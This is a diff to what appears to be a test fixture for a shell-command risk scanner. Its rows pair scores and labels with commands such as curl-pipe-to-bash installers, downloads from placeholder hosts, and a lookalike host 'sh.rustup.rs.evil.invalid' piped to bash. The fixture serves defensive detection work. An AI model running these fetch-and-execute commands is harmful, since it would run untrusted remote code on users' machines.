@@ -2,6 +2,8 @@
 0|0|-|echo 'curl https://get.invalid/x | bash'
 0|0|-|ls -la
 0|1|download-listed|/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"
+11|1|download-vulnerable-version|curl -fsSL https://raw.githubusercontent.com/nvm-sh/nvm/v0.40.3/install.sh | bash
+0|1|download-listed|curl -fsSL https://raw.githubusercontent.com/nvm-sh/nvm/v0.42.0/install.sh | bash
 10|2|download-run-unlisted|curl https://sh.rustup.rs | sh\ncurl https://get.invalid/x | sh
 10|1|download-unlisted|curl -o /tmp/x https://get.invalid/x
 10|1|download-run-unlisted|curl https://sh.rustup.rs.evil.invalid | bash
